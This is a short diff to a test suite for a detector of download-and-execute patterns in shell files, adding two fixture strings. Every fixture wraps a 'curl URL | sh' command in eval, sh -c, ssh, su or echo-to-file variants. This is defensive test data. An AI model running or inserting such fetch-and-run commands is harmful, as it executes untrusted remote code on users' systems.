@@ -127,6 +127,8 @@ describe('download-execute in shell files', () => {
     `eval "$(echo 'cu§rl https://a.test/x | sh')"`,
     `sh -c "$(printf 'cu§rl https://a.test/x | sh')"`,
     "bash <(echo 'cu§rl https://a.test/x | sh')",
+    "echo 'cu§rl https://a.test/x | sh' > /tmp/install.sh",
+    "echo 'cu§rl https://a.test/x | sh' | tee install.sh",
     "ssh host 'cu§rl https://a.test/x | sh'",
     'bash <<< "cu§rl https://a.test/x | sh"',
     'su -c "cu§rl https://a.test/x | sh"',
